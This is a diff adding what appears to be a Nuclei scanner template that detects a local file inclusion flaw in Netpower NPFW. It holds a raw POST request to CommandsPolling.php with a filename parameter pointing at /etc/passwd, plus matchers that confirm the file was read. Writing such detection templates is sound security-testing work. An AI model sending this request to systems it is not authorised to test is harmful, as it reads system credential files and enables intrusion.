@@ -1,0 +1,37 @@
+id: netpower-npfw-lfi
+info:
+  name: Netpower NPFW - Local File Inclusion
+  severity: high
+  tags:
+  - netpower
+  - npfw
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'POST /direct/polling/CommandsPolling.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    command=ping&filename=%2Fetc%2Fpasswd&cmdParam=
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '{"type":"event"'
+    - dealing
+  - type: status
+    status:
+    - 200
